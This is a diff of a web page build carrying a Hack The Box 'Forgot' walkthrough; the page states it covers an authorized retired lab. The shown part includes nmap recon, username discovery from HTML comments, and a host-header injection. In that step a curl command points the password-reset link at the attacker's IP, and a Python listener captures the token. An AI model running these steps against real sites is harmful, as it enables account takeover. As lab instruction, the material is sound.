@@ -1,34 +1,34 @@
 2:"$Sreact.fragment"
 3:I[7121,[],""]
 4:I[4581,[],""]
-b:"static/chunks/500-fc3b64d9ff4a32a7.js"
-c:"static/chunks/app/writing/%5Bslug%5D/page-e25781ce782603f2.js"
-d:I[8500,["500","$b","851","$c"],""]
+b:"static/chunks/756-2961afd2408d2d90.js"
+c:"static/chunks/app/writing/%5Bslug%5D/page-2e96565c57eeecec.js"
+d:I[1704,["756","$b","851","$c"],"SiteLink"]
 e:"MobileNavigation"
-f:I[7549,["500","$b","851","$c"],"$e"]
-1b:"ViewportBoundary"
-1c:I[484,[],"$1b"]
-1d:"MetadataBoundary"
-1e:I[484,[],"$1d"]
-1f:"$Sreact.suspense"
+f:I[7549,["756","$b","851","$c"],"$e"]
+1a:"ViewportBoundary"
+1b:I[484,[],"$1a"]
+1c:"MetadataBoundary"
+1d:I[484,[],"$1c"]
+1e:"$Sreact.suspense"
 6:X
 6:C
 7:X
-a:[["children",{"s":"__PAGE__","h":160,"d":{"r":["$","$2","c",{"children":[[["$","header",null,{"className":"site-header","children":["$","div",null,{"className":"shell header-inner","children":[["$","$Ld",null,{"className":"brand","href":"/","aria-label":"CyberKareem home","prefetch":false,"children":[["$","span",null,{"className":"recon-prism-chip","children":["$","svg",null,{"className":"recon-prism-mark","viewBox":"0 0 116 100","fill":"none","aria-hidden":"true","children":[["$","g",null,{"className":"recon-prism-glyph","children":[["$","path",null,{"d":"M14 30 L33 50 L14 70","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}],["$","path",null,{"d":"M48 24 V76 M48 50 L72 24 M48 50 L72 76","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}]]}],["$","rect",null,{"className":"recon-prism-cursor","x":"86","y":"54","width":"16","height":"22","rx":"2","fill":"currentColor"}]]}]}],["$","span",null,{"children":"CyberKareem"}]]}],["$","nav",null,{"className":"desktop-nav","aria-label":"Primary navigation","children":[["$","$Ld","/projects",{"href":"/projects","prefetch":false,"children":"Projects"}],["$","$Ld","/research",{"href":"/research","prefetch":false,"children":"Research"}],["$","$Ld","/writing",{"href":"/writing","prefetch":false,"aria-current":"page","children":"Writing"}],["$","$Ld","/services",{"href":"/services","prefetch":false,"children":"Services"}]]}],["$","a",null,{"className":"header-social","href":"https://www.linkedin.com/in/cyberkareem/","target":"_blank","rel":"noopener noreferrer","children":["LinkedIn ",["$","span",null,{"aria-hidden":"true","children":"↗"}]]}],["$","$Ld",null,{"className":"utility-link","href":"/contact#professional-enquiries","prefetch":false,"children":["Contact ",["$","span",null,{"aria-hidden":"true","children":"→"}]]}],["$","$Lf",null,{"items":[{"label":"Projects","href":"/projects"},{"label":"Research","href":"/research"},{"label":"Writing","href":"/writing"},{"label":"Services","href":"/services"},{"label":"Contact","href":"/contact"},{"label":"LinkedIn","href":"https://www.linkedin.com/in/cyberkareem/"}],"activePath":"/writing"}]]}]}],["$","main",null,{"id":"main-content","tabIndex":-1,"className":"article-main","children":[["$","article",null,{"className":"writing-article","children":[["$","header",null,{"className":"article-hero shell","children":[["$","div",null,{"className":"article-hero-copy","children":[["$","nav",null,{"className":"article-breadcrumb","aria-label":"Breadcrumb","children":[["$","$Ld",null,{"href":"/writing","children":"Writing"}],["$","span",null,{"aria-hidden":"true","children":"/"}],["$","$Ld",null,{"href":"/writing/?category=labs#writing-search-title","children":"Hack The Box"}]]}],["$","p",null,{"className":"page-eyebrow","children":"Hack The Box"}],["$","h1",null,{"children":"Hack The Box: Forgot Walkthrough"}],["$","p",null,{"className":"article-dek","children":"Host-header injection takes over a user account, web cache deception leaks SSH credentials from an administrator view, and unsafe TensorFlow expression handling in a sudo script executes a database-supplied payload as root."}],["$","aside",null,{"className":"article-signal-deck article-record-summary article-record-summary-htb","data-article-signal-kind":"lab","aria-label":"Article summary","children":[null,[["$","div",null,{"className":"article-record-summary-heading","children":[["$","span",null,{"children":"Authorized retired lab"}],["$","strong",null,{"children":"Forgot"}],["$","small",null,{"children":"Linux · Medium"}]]}],["$","dl",null,{"children":[["$","div",null,{"children":[["$","dt",null,{"children":"Status"}],["$","dd",null,{"children":"Retired"}]]}],["$","div",null,{"children":[["$","dt",null,{"children":"Verified"}],["$","dd",null,{"children":["$","time",null,{"dateTime":"2026-07-12","children":"12 Jul 2026"}]}]]}],["$","div",null,{"children":[["$","dt",null,{"children":"Published"}],["$","dd",null,{"children":["$","time",null,{"dateTime":"2026-06-11T15:09:33.000Z","children":"11 Jun 2026"}]}]]}]]}],["$","div",null,{"className":"article-record-summary-source","children":[["$","span",null,{"children":["Abdullah Kareem",". This walkthrough covers an authorized lab. Use these techniques only on systems you own or are explicitly authorized to test."]}],["$","a",null,{"href":"https://www.hackthebox.com/machines/forgot","target":"_blank","rel":"nofollow noopener noreferrer","children":["Official machine page"," ","$L10","$L11"]}]]}]],null,null]}]]}],"$L12"]}],"$L13","$L14"]}],"$L15"]}],"$L16","$L17"],["$L18"],"$L19"]}],"p":"$@1a","v":null,"s":"$7"}}]]
+a:[["children",{"s":"__PAGE__","h":160,"d":{"r":["$","$2","c",{"children":[[["$","header",null,{"className":"site-header","children":[["$","div",null,{"className":"shell header-inner","children":[["$","$Ld",null,{"className":"brand","href":"/","aria-label":"CyberKareem home","children":[["$","span",null,{"className":"recon-prism-chip","children":["$","svg",null,{"className":"recon-prism-mark","viewBox":"0 0 116 100","fill":"none","aria-hidden":"true","children":[["$","g",null,{"className":"recon-prism-glyph","children":[["$","path",null,{"d":"M14 30 L33 50 L14 70","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}],["$","path",null,{"d":"M48 24 V76 M48 50 L72 24 M48 50 L72 76","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}]]}],["$","rect",null,{"className":"recon-prism-cursor","x":"86","y":"54","width":"16","height":"22","rx":"2","fill":"currentColor"}]]}]}],["$","span",null,{"children":"CyberKareem"}]]}],["$","nav",null,{"className":"desktop-nav","aria-label":"Primary navigation","children":[["$","$Ld","/projects",{"href":"/projects","children":"Projects"}],["$","$Ld","/research",{"href":"/research","children":"Research"}],["$","$Ld","/writing",{"href":"/writing","aria-current":"page","children":"Writing"}],["$","$Ld","/services",{"href":"/services","children":"Services"}]]}],["$","a",null,{"className":"header-social","href":"https://www.linkedin.com/in/cyberkareem/","target":"_blank","rel":"noopener noreferrer","children":["LinkedIn ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","$Ld",null,{"className":"utility-link","href":"/contact#professional-enquiries","children":["Contact ",["$","span",null,{"aria-hidden":"true","children":"→"}]]}],["$","$Lf",null,{"items":[{"label":"Projects","href":"/projects"},{"label":"Research","href":"/research"},{"label":"Writing","href":"/writing"},{"label":"Services","href":"/services"},{"label":"Contact","href":"/contact"},{"label":"LinkedIn","href":"https://www.linkedin.com/in/cyberkareem/"}],"activePath":"/writing"}]]}],["$","progress",null,{"className":"article-reading-progress","max":100,"value":0,"aria-label":"Article reading progress"}]]}],["$","main",null,{"id":"main-content","tabIndex":-1,"className":"article-main","children":[["$","article",null,{"className":"writing-article","children":[["$","header",null,{"className":"article-hero shell","children":[["$","div",null,{"className":"article-hero-copy","children":[["$","nav",null,{"className":"article-breadcrumb","aria-label":"Breadcrumb","children":[["$","$Ld",null,{"href":"/writing","children":"Writing"}],["$","span",null,{"aria-hidden":"true","children":"/"}],["$","$Ld",null,{"href":"/writing/?category=labs#writing-finder","children":"Hack The Box"}]]}],["$","p",null,{"className":"page-eyebrow","children":"Hack The Box"}],["$","h1",null,{"children":[["$","span",null,{"className":"article-title-lead","children":"Hack The Box:"}],[" Forgot Walkthrough"]]}],["$","p",null,{"className":"article-dek","children":"Host-header injection takes over a user account, web cache deception leaks SSH credentials from an administrator view, and unsafe TensorFlow expression handling in a sudo script executes a database-supplied payload as root."}],["$","aside",null,{"className":"article-signal-deck article-record-summary article-record-summary-htb","data-article-signal-kind":"lab","aria-label":"Article summary","children":[null,[["$","div",null,{"className":"article-record-summary-heading","children":[["$","span",null,{"children":"Authorized retired lab"}],["$","strong",null,{"children":"Forgot"}],["$","small",null,{"children":["Linux"," · ","Medium"]}]]}],["$","dl",null,{"children":[["$","div",null,{"children":[["$","dt",null,{"children":"Status"}],["$","dd",null,{"children":"Retired"}]]}],["$","div",null,{"children":[["$","dt",null,{"children":"Verified"}],["$","dd",null,{"children":["$","time",null,{"dateTime":"2026-07-12","children":"12 Jul 2026"}]}]]}],["$","div",null,{"children":[["$","dt",null,{"children":"Published"}],["$","dd",null,{"children":["$","time",null,{"dateTime":"2026-06-11T15:09:33.000Z","children":"11 Jun 2026"}]}]]}]]}],["$","div",null,{"className":"article-record-summary-source","children":[["$","span",null,{"children":["Abdullah Kareem",". This walkthrough covers an authorized lab. Use these techniques only on systems you own or are explicitly authorized to test."]}],"$L10"]}]],null,null]}]]}],"$L11"]}],"$L12","$L13"]}],"$L14"]}],"$L15","$L16"],["$L17"],"$L18"]}],"p":"$@19","v":null,"s":"$7"}}]]
 8:[["children",{"s":{"n":"slug","t":"d","k":"hackthebox-forgot-walkthrough","s":[]},"h":65632,"d":{"r":["$","$2","c",{"children":[null,["$","$L3",null,{"parallelRouterKey":"children","template":["$","$L4",null,{}]}]]}],"p":"$@9","v":"$6","s":"$7"},"c":"$Qa"}]]
 1:[["children",{"s":"writing","h":131136,"d":{"r":["$","$2","c",{"children":[null,["$","$L3",null,{"parallelRouterKey":"children","template":["$","$L4",null,{}]}]]}],"p":"$@5","v":"$6","s":"$7"},"c":"$Q8"}]]
-0:{"t":{"t":{"s":"","h":131088,"c":"$Q1"},"h":{"r":["$","$2","h",{"children":[null,["$","$L1c",null,{"children":[["$","meta","0",{"charSet":"utf-8"}],["$","meta","1",{"name":"viewport","content":"width=device-width, initial-scale=1"}],["$","meta","2",{"name":"theme-color","content":"#f0efec"}],["$","meta","3",{"name":"color-scheme","content":"light"}]]}],["$","$L1e",null,{"children":[["$","div",null,{"hidden":true,"children":["$","$1f",null,{"name":"Next.Metadata","children":[["$","title","0",{"children":"Hack The Box: Forgot Walkthrough | CyberKareem"}],["$","meta","1",{"name":"description","content":"Host-header injection takes over a user account, web cache deception leaks SSH credentials from an administrator view, and unsafe TensorFlow expression."}],["$","meta","2",{"name":"application-name","content":"CyberKareem"}],["$","link","3",{"rel":"author","href":"https://cyberkareem.com"}],["$","meta","4",{"name":"author","content":"Abdullah Kareem"}],["$","link","5",{"rel":"manifest","href":"/site.webmanifest"}],["$","meta","6",{"name":"keywords","content":"CyberKareem,Abdullah Kareem,security researcher,penetration tester,CVE researcher,offensive security,responsible disclosure,web application penetration testing,API security assessment,mobile application security,cloud security review,AWS security assessment,Azure security assessment,Google Cloud security assessment,application security consulting,smart contract security review"}],["$","meta","7",{"name":"referrer","content":"strict-origin-when-cross-origin"}],["$","meta","8",{"name":"creator","content":"Abdullah Kareem"}],["$","meta","9",{"name":"publisher","content":"CyberKareem"}],["$","meta","10",{"name":"robots","content":"noindex, follow"}],["$","link","11",{"rel":"canonical","href":"https://cyberkareem.com/writing/hackthebox-forgot-walkthrough/"}],["$","meta","12",{"property":"og:title","content":"Hack The Box: Forgot Walkthrough"}],["$","meta","13",{"property":"og:description","content":"Host-header injection takes over a user account, web cache deception leaks SSH credentials from an administrator view, and unsafe TensorFlow expression."}],["$","meta","14",{"property":"og:url","content":"https://cyberkareem.com/writing/hackthebox-forgot-walkthrough/"}],["$","meta","15",{"property":"og:site_name","content":"CyberKareem"}],["$","meta","16",{"property":"og:locale","content":"en_US"}],["$","meta","17",{"property":"og:image","content":"https://cyberkareem.com/social/v2/writing/hackthebox-forgot-walkthrough.png"}],["$","meta","18",{"property":"og:image:secure_url","content":"https://cyberkareem.com/social/v2/writing/hackthebox-forgot-walkthrough.png"}],["$","meta","19",{"property":"og:image:type","content":"image/png"}],["$","meta","20",{"property":"og:image:width","content":"1200"}],["$","meta","21",{"property":"og:image:height","content":"630"}],["$","meta","22",{"property":"og:image:alt","content":"Hack The Box: Forgot Walkthrough | Hack The Box by CyberKareem"}],["$","meta","23",{"property":"og:type","content":"article"}],["$","meta","24",{"property":"article:published_time","content":"2026-06-11T15:09:33.000Z"}],["$","meta","25",{"property":"article:modified_time","content":"2026-06-11T15:09:33.000Z"}],["$","meta","26",{"property":"article:author","content":"https://cyberkareem.com"}],["$","meta","27",{"name":"twitter:card","content":"summary_large_image"}],["$","meta","28",{"name":"twitter:creator","content":"@CyberKareem"}],["$","meta","29",{"name":"twitter:title","content":"Hack The Box: Forgot Walkthrough"}],["$","meta","30",{"name":"twitter:description","content":"Host-header injection takes over a user account, web cache deception leaks SSH credentials from an administrator view, and unsafe TensorFlow expression."}],["$","meta","31",{"name":"twitter:image","content":"https://cyberkareem.com/social/v2/writing/hackthebox-forgot-walkthrough.png"}],["$","meta","32",{"name":"twitter:image:alt","content":"Hack The Box: Forgot Walkthrough | Hack The Box by CyberKareem"}],["$","meta","33",{"name":"twitter:image:width","content":"1200"}],["$","meta","34",{"name":"twitter:image:height","content":"630"}],"$L20","$L21","$L22","$L23","$L24","$L25"]}]}],null]}],null]}],"p":"$@26","v":null,"s":"$7"}},"a":"$@27","u":"$@28","b":"ddC_RcSmY2laJBHPkFOkc"}
-29:"ArticleReadingGuide"
-2a:I[8945,["500","$b","851","$c"],"$29"]
-2d:I[484,[],"OutletBoundary"]
-2f:I[6869,[],"IconMark"]
+0:{"t":{"t":{"s":"","h":131088,"c":"$Q1"},"h":{"r":["$","$2","h",{"children":[null,["$","$L1b",null,{"children":[["$","meta","0",{"charSet":"utf-8"}],["$","meta","1",{"name":"viewport","content":"width=device-width, initial-scale=1"}],["$","meta","2",{"name":"theme-color","content":"#131316"}],["$","meta","3",{"name":"color-scheme","content":"light"}]]}],["$","$L1d",null,{"children":[["$","div",null,{"hidden":true,"children":["$","$1e",null,{"name":"Next.Metadata","children":[["$","title","0",{"children":"Hack The Box: Forgot Walkthrough | CyberKareem"}],["$","meta","1",{"name":"description","content":"Host-header injection takes over a user account, web cache deception leaks SSH credentials from an administrator view..."}],["$","meta","2",{"name":"application-name","content":"CyberKareem"}],["$","link","3",{"rel":"author","href":"https://cyberkareem.com"}],["$","meta","4",{"name":"author","content":"Abdullah Kareem"}],["$","link","5",{"rel":"manifest","href":"/site.webmanifest"}],["$","meta","6",{"name":"keywords","content":"CyberKareem,Abdullah Kareem,security researcher,penetration tester,CVE researcher,offensive security,responsible disclosure,web application penetration testing,API security assessment,mobile application security,cloud security review,AWS security assessment,Azure security assessment,Google Cloud security assessment,application security consulting,smart contract security review"}],["$","meta","7",{"name":"referrer","content":"strict-origin-when-cross-origin"}],["$","meta","8",{"name":"creator","content":"Abdullah Kareem"}],["$","meta","9",{"name":"publisher","content":"CyberKareem"}],["$","meta","10",{"name":"robots","content":"noindex, follow"}],["$","link","11",{"rel":"canonical","href":"https://cyberkareem.com/writing/hackthebox-forgot-walkthrough/"}],["$","meta","12",{"property":"og:title","content":"Hack The Box: Forgot Walkthrough"}],["$","meta","13",{"property":"og:description","content":"Host-header injection takes over a user account, web cache deception leaks SSH credentials from an administrator view..."}],["$","meta","14",{"property":"og:url","content":"https://cyberkareem.com/writing/hackthebox-forgot-walkthrough/"}],["$","meta","15",{"property":"og:site_name","content":"CyberKareem"}],["$","meta","16",{"property":"og:locale","content":"en_US"}],["$","meta","17",{"property":"og:image","content":"https://cyberkareem.com/social/v2/writing/hackthebox-forgot-walkthrough.png"}],["$","meta","18",{"property":"og:image:secure_url","content":"https://cyberkareem.com/social/v2/writing/hackthebox-forgot-walkthrough.png"}],["$","meta","19",{"property":"og:image:type","content":"image/png"}],["$","meta","20",{"property":"og:image:width","content":"1200"}],["$","meta","21",{"property":"og:image:height","content":"630"}],["$","meta","22",{"property":"og:image:alt","content":"Hack The Box: Forgot Walkthrough | Hack The Box by CyberKareem"}],["$","meta","23",{"property":"og:type","content":"article"}],["$","meta","24",{"property":"article:published_time","content":"2026-06-11T15:09:33.000Z"}],["$","meta","25",{"property":"article:modified_time","content":"2026-06-11T15:09:33.000Z"}],["$","meta","26",{"property":"article:author","content":"https://cyberkareem.com"}],["$","meta","27",{"name":"twitter:card","content":"summary_large_image"}],["$","meta","28",{"name":"twitter:creator","content":"@CyberKareem"}],["$","meta","29",{"name":"twitter:title","content":"Hack The Box: Forgot Walkthrough"}],["$","meta","30",{"name":"twitter:description","content":"Host-header injection takes over a user account, web cache deception leaks SSH credentials from an administrator view..."}],["$","meta","31",{"name":"twitter:image","content":"https://cyberkareem.com/social/v2/writing/hackthebox-forgot-walkthrough.png"}],["$","meta","32",{"name":"twitter:image:alt","content":"Hack The Box: Forgot Walkthrough | Hack The Box by CyberKareem"}],["$","meta","33",{"name":"twitter:image:width","content":"1200"}],["$","meta","34",{"name":"twitter:image:height","content":"630"}],["$","link","35",{"rel":"icon","href":"/favicon.ico","type":"image/x-icon","sizes":"16x16 32x32 48x48"}],["$","link","36",{"rel":"icon","href":"/icon.svg","type":"image/svg+xml"}],"$L1f","$L20","$L21","$L22"]}]}],null]}],null]}],"p":"$@23","v":null,"s":"$7"}},"a":"$@24","u":"$@25","b":"NKzrcSzNK4fmrwwktyfg-"}
+26:I[1869,["756","$b","851","$c"],"Optional"]
+27:"ArticleReadingGuide"
+28:I[8725,["756","$b","851","$c"],"$27"]
+2b:I[484,[],"OutletBoundary"]
+2d:I[6869,[],"IconMark"]
 :HL["/writing/covers/hackthebox-forgot-walkthrough.webp","image",{"fetchPriority":"high"}]
-:HL["/_next/static/css/e41a53810bf6bdce.css","style"]
-10:["$","span",null,{"aria-hidden":"true","children":"↗"}]
-11:["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]
-12:["$","figure",null,{"className":"article-cover article-cover-machine","children":[["$","div",null,{"className":"article-cover-art","children":["$","img",null,{"src":"/writing/covers/hackthebox-forgot-walkthrough.webp","width":300,"height":300,"alt":"Hack The Box Forgot machine avatar","loading":"eager","decoding":"async","fetchPriority":"high"}]}],["$","figcaption",null,{"children":[["$","span",null,{"children":"Official Forgot machine artwork, used for identification. Hack The Box is not affiliated with CyberKareem."}],["$","a",null,{"href":"https://www.hackthebox.com/machines/forgot","target":"_blank","rel":"nofollow noopener noreferrer","children":["Official Hack The Box machine page"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}]]}]]}]
-13:["$","div",null,{"className":"article-rule"}]
-2b:T6269,<p><strong>Difficulty:</strong> Medium<br><strong>OS:</strong> Linux (Ubuntu 20.04)<br><strong>Attacker IP:</strong> 10.10.16.84<br><strong>Target IP:</strong> 10.129.228.104<br><strong>User flag:</strong> <code>bbe7f96[redacted]6779a759</code><br><strong>Root flag:</strong> <code>1b78189[redacted]39911289e</code>  </p>
+:HL["/_next/static/css/096f4e30bf4f349c.css","style"]
+10:["$","a",null,{"href":"https://www.hackthebox.com/machines/forgot","target":"_blank","rel":"nofollow noopener noreferrer","children":["Official machine page"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}]
+11:["$","figure",null,{"className":"article-cover article-cover-machine","children":[["$","div",null,{"className":"article-cover-art","children":["$","img",null,{"src":"/writing/covers/hackthebox-forgot-walkthrough.webp","width":300,"height":300,"alt":"Hack The Box Forgot machine avatar","loading":"eager","decoding":"async","fetchPriority":"high"}]}],["$","figcaption",null,{"children":[["$","span",null,{"children":"Official Forgot machine artwork, used for identification. Hack The Box is not affiliated with CyberKareem."}],["$","a",null,{"href":"https://www.hackthebox.com/machines/forgot","target":"_blank","rel":"nofollow noopener noreferrer","children":["Official Hack The Box machine page"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}]]}]]}]
+12:["$","div",null,{"className":"article-rule"}]
+29:T72aa,<p><strong>Difficulty:</strong> Medium<br><strong>OS:</strong> Linux (Ubuntu 20.04)<br><strong>Attacker IP:</strong> 10.10.16.84<br><strong>Target IP:</strong> 10.129.228.104<br><strong>User flag:</strong> <code>bbe7f96[redacted]6779a759</code><br><strong>Root flag:</strong> <code>1b78189[redacted]39911289e</code>  </p>
 <hr>
 <h2 id="overview">Overview</h2>
 <p>Forgot is a Medium-difficulty Linux machine that chains together four distinct attack techniques:</p>
@@ -36,19 +36,19 @@ a:[["children",{"s":"__PAGE__","h":160,"d":{"r":["$","$2","c",{"children":[[["$"
 <li><strong>Username enumeration</strong> via HTML source code</li>
 <li><strong>Host Header Injection</strong> to hijack a password reset link</li>
 <li><strong>Web Cache Deception</strong> abusing a Varnish reverse proxy to steal an admin session</li>
-<li><strong>CVE-2022-29216</strong> : a TensorFlow <code>eval()</code> injection for privilege escalation to root</li>
+<li><strong>CVE-2022-29216</strong>: a TensorFlow <code class="article-code-short">eval()</code> injection for privilege escalation to root</li>
 </ol>
 <p>Each step builds on the last. There is no single magic exploit - it requires reading the application carefully, understanding how caches work, and knowing how a trusted Python script can be weaponized.</p>
 <hr>
 <h2 id="phase-1-reconnaissance">Phase 1: Reconnaissance</h2>
 <h3 id="step-1-port-scanning-with-nmap">Step 1: Port Scanning with nmap</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 1"><code class="language-bash" data-language="bash">nmap -p- --min-rate 10000 10.129.228.104
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 1"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">nmap -p- --min-rate 10000 10.129.228.104
 </code></pre>
 <p><strong>Output:</strong></p>
-<pre tabindex="0" aria-label="Code or terminal block 2"><code>22/tcp open  ssh
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 2"><span class="article-code-toolbar" data-language="text"></span><code>22/tcp open  ssh
 80/tcp open  http
 </code></pre>
-<p><strong>Reason:</strong><br>Start by identifying exposed services. <code>nmap</code> sends TCP SYN packets to every port (1-65535) and reports which ones respond. <code>-p-</code> means all ports, <code>--min-rate 10000</code> sends packets fast to avoid waiting forever.</p>
+<p><strong>Reason:</strong><br>Start by identifying exposed services. <code class="article-code-short">nmap</code> sends TCP SYN packets to every port (1-65535) and reports which ones respond. <code class="article-code-short">-p-</code> means all ports, <code><span class="whole-word">--min</span>-rate 10000</code> sends packets fast to avoid waiting forever.</p>
 <p><br>Two ports means a small attack surface. SSH (22) is almost never exploitable directly without credentials. HTTP (80) is always interesting - it's a web application, and web apps have logic bugs, misconfigurations, and user-supplied input. That's where we focus first.</p>
 <p><strong>What we learned:</strong>  </p>
 <ul>
@@ -57,21 +57,21 @@ a:[["children",{"s":"__PAGE__","h":160,"d":{"r":["$","$2","c",{"children":[[["$"
 </ul>
 <hr>
 <h3 id="step-2-fingerprinting-the-web-stack">Step 2: Fingerprinting the Web Stack</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 3"><code class="language-bash" data-language="bash">curl -s http://10.129.228.104 | grep -i 'robert\|dev\|fix'
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 3"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">curl -s http://10.129.228.104 | grep -i 'robert\|dev\|fix'
 </code></pre>
 <p><strong>But first - why look at the source code?</strong></p>
 <p>When you visit a website in a browser, you only see what the developer intended. But the raw HTML source often contains comments, debug notes, developer annotations, and accidentally leaked information that was never meant to be seen by users.</p>
 <p>Developers often leave comments like:</p>
-<pre tabindex="0" aria-label="html code or terminal block 4"><code class="language-html" data-language="html">&lt;!-- TODO: fix this before release --&gt;
+<pre data-code-bar role="group" tabindex="0" aria-label="html code, block 4"><span class="article-code-toolbar" data-language="html"></span><code class="language-html" data-language="html">&lt;!-- TODO: fix this before release --&gt;
 &lt;!-- Q1 release fix by robert-dev-367120 --&gt;
 </code></pre>
-<p>These are invisible in the browser but visible if you <code>curl</code> or "View Source".</p>
-<p><strong>Why we grep for <code>robert</code>:</strong><br>We're looking for anything that looks like a username. The writeup hinted at a <code>robert-dev-XXXXX</code> pattern. The number at the end is based on your HTB tunnel IP - HTB does this so players on shared labs don't interfere with each other.</p>
+<p>These are invisible in the browser but visible if you <code class="article-code-short">curl</code> or "View Source".</p>
+<p><strong>Why we grep for <code class="article-code-short">robert</code>:</strong><br>We're looking for anything that looks like a username. The writeup hinted at a <code>robert-dev-XXXXX</code> pattern. The number at the end is based on your HTB tunnel IP - HTB does this so players on shared labs don't interfere with each other.</p>
 <p><strong>Output:</strong></p>
-<pre tabindex="0" aria-label="html code or terminal block 5"><code class="language-html" data-language="html">&lt;!-- Q1 release fix by robert-dev-367120 --&gt;
+<pre data-code-bar role="group" tabindex="0" aria-label="html code, block 5"><span class="article-code-toolbar" data-language="html"></span><code class="language-html" data-language="html">&lt;!-- Q1 release fix by robert-dev-367120 --&gt;
 </code></pre>
 <p><strong>What we learned:</strong><br>A valid username: <code>robert-dev-367120</code>. This is valuable - the "Forgot Password" feature requires a valid username.</p>
-<p><br>Do not trust that a web page only contains what you see. read the source. Developers are human - they leave breadcrumbs.</p>
+<p><br>Do not trust that a web page only contains what you see. Read the source. Developers are human - they leave breadcrumbs.</p>
 <hr>
 <h2 id="phase-2-host-header-injection">Phase 2: Host Header Injection</h2>
 <h3 id="background-how-password-reset-works-and-how-it-goes-wrong">Background: How Password Reset Works (and How It Goes Wrong)</h3>
@@ -83,81 +83,81 @@ a:[["children",{"s":"__PAGE__","h":160,"d":{"r":["$","$2","c",{"children":[[["$"
 <li>The server emails that link to the user</li>
 </ol>
 <p>The vulnerability here: <strong>how does the server know what domain to put in the link?</strong></p>
-<p>A lazy/insecure way is to take the <code>Host</code> HTTP header from the incoming request. That header is normally set by your browser to the domain you're visiting. But there's <strong>nothing stopping you from changing it</strong>.</p>
-<p>If the server uses <code>Host</code> to build the reset URL and you set <code>Host: 10.10.16.84</code>, the server will generate:</p>
-<pre tabindex="0" aria-label="Code or terminal block 6"><code>http://10.10.16.84/reset?token=REDACTED
+<p>A lazy/insecure way is to take the <code class="article-code-short">Host</code> HTTP header from the incoming request. That header is normally set by your browser to the domain you're visiting. But there's <strong>nothing stopping you from changing it</strong>.</p>
+<p>If the server uses <code class="article-code-short">Host</code> to build the reset URL and you set <code>Host: 10.10.16.84</code>, the server will generate:</p>
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 6"><span class="article-code-toolbar" data-language="text"></span><code>http://10.10.16.84/reset?token=REDACTED
 </code></pre>
 <p>...and send that link to the user. When the user (or the bot) clicks it, the request - including the secret token - goes to <strong>your</strong> machine instead of the legitimate server.</p>
 <p>This is called <strong>Host Header Injection</strong>.</p>
 <hr>
 <h3 id="step-3-start-a-listener">Step 3: Start a Listener</h3>
 <p>On your Kali machine (needs port 80 open):</p>
-<pre tabindex="0" aria-label="bash code or terminal block 7"><code class="language-bash" data-language="bash">sudo python3 -m http.server 80
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 7"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">sudo python3 -m http.server 80
 </code></pre>
-<p><strong>Why port 80:</strong><br>The reset link will be <code>http://</code> (not HTTPS), so it will connect to port 80. We run Python's built-in HTTP server to receive and log any incoming HTTP requests.</p>
+<p><strong>Why port 80:</strong><br>The reset link will be <code class="article-code-short">http://</code> (not HTTPS), so it will connect to port 80. We run Python's built-in HTTP server to receive and log any incoming HTTP requests.</p>
 <p><strong>Why sudo:</strong><br>Ports below 1024 require root privileges on Linux.</p>
 <p><br>We're setting up a "catch" before we cast the line. We need our listener running before we trigger the password reset, otherwise the request arrives and nobody is home to record it.</p>
 <hr>
 <h3 id="step-4-trigger-the-password-reset-with-a-poisoned-host-header">Step 4: Trigger the Password Reset with a Poisoned Host Header</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 8"><code class="language-bash" data-language="bash">curl -s "http://10.129.228.104/forgot?username=robert-dev-367120" -H "Host: 10.10.16.84"
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 8"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">curl -s "http://10.129.228.104/forgot?username=robert-dev-367120" -H "Host: 10.10.16.84"
 </code></pre>
 <p><strong>Breaking this down:</strong></p>
 <ul>
-<li><code>curl -s</code> : silent mode, suppresses progress meter</li>
-<li><code>"http://10.129.228.104/forgot?username=robert-dev-367120"</code> : the forgot password endpoint with our discovered username</li>
-<li><code>-H "Host: 10.10.16.84"</code> : override the Host header with our attacker IP</li>
+<li><code class="article-code-short">curl -s</code>: silent mode, suppresses progress meter</li>
+<li><code>"http://10.129.228.104/forgot?username=robert-dev-367120"</code>: the forgot password endpoint with our discovered username</li>
+<li><code><span class="whole-word">-H</span> "Host: 10.10.16.84"</code>: override the Host header with our attacker IP</li>
 </ul>
 <p><strong>What happens on the server (from the source code):</strong></p>
-<pre tabindex="0" aria-label="python code or terminal block 9"><code class="language-python" data-language="python">link = 'http://' + request.headers.get('host') + '/reset?token=' + token
+<pre data-code-bar role="group" tabindex="0" aria-label="python code, block 9"><span class="article-code-toolbar" data-language="python"></span><code class="language-python" data-language="python">link = 'http://' + request.headers.get('host') + '/reset?token=' + token
 </code></pre>
-<p>The server literally concatenates our <code>Host</code> header into the reset link. It stores that link in the database. The bot clicks it. Our server receives the request.</p>
+<p>The server literally concatenates our <code class="article-code-short">Host</code> header into the reset link. It stores that link in the database. The bot clicks it. Our server receives the request.</p>
 <p><strong>Wait ~60 seconds</strong> and watch the Python HTTP server terminal:</p>
-<pre tabindex="0" aria-label="Code or terminal block 10"><code>10.129.228.104 - - [09/Jun/2026 10:56:01] "GET /reset?token=REDACTED HTTP/1.1" 404 -
